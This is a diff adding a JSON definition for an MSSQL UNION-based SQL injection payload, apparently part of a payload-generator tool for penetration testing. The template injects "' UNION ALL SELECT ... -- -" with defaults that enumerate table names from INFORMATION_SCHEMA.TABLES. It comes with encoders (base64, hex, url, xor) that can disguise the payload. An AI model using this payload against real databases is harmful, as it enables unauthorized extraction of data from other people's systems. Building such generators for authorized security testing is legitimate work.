@@ -1,0 +1,46 @@
+{
+  "id": "sqli.mssql.union",
+  "category": "sqli",
+  "name": "MSSQL UNION-based injection",
+  "description": "UNION ALL SELECT; MSSQL uses + concat and -- comment.",
+  "fields": [
+    {
+      "name": "columns",
+      "type": "string",
+      "label": "SELECT columns",
+      "default": "1,2,CAST(TABLE_NAME AS varchar(max))",
+      "description": "Comma-separated columns/expressions to select"
+    },
+    {
+      "name": "table",
+      "type": "string",
+      "label": "FROM table",
+      "default": "INFORMATION_SCHEMA.TABLES",
+      "description": "Target table/view"
+    },
+    {
+      "name": "where",
+      "type": "string",
+      "label": "WHERE clause",
+      "default": "WHERE TABLE_CATALOG=DB_NAME()",
+      "description": "Optional filter (include the WHERE keyword)",
+      "required": false
+    }
+  ],
+  "template": "' UNION ALL SELECT {{columns}} FROM {{table}} {{where}}-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
